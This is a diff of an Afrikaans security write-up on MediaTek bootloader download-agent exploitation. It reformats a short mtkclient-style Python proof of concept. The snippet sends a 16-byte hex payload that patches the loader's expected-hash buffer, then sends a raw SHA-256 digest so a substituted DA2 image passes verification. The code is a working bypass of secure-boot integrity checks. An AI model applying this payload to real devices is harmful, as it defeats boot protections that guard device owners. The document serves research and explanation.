@@ -23,13 +23,13 @@ Op geaffekteerde loaders kan die ongekontroleerde adres en grootte ’n aanvalle
 ## Minimum PoC-patroon (mtkclient-styl)
 ```python
 if self.xsend(self.Cmd.BOOT_TO):
-payload = bytes.fromhex("a4de2200000000002000000000000000")
-if self.xsend(payload) and self.status() == 0:
-import hashlib
-da_hash = hashlib.sha256(self.daconfig.da2).digest()
-if self.xsend(da_hash):
-self.status()
-self.info("All good!")
+    payload = bytes.fromhex("a4de2200000000002000000000000000")
+    if self.xsend(payload) and self.status() == 0:
+        import hashlib
+        da_hash = hashlib.sha256(self.daconfig.da2).digest()
+        if self.xsend(da_hash):
+            self.status()
+            self.info("All good!")
 ```
 - Die 16-byte `payload` reproduseer die blob wat in die betaalde-tool workflow waargeneem is en deur die gepubliseerde implementering gebruik word om die verwagte-hash-buffer te patch. Dit is loader-spesifiek, nie 'n draagbare hash-slot-patch vir elke SoC of DA nie.<sup>[[1]](#references)[[2]](#references)</sup>
 - `sha256(...).digest()` stuur rou bytes (nie hex nie), sodat DA1 teen die gepatchde buffer vergelyk.
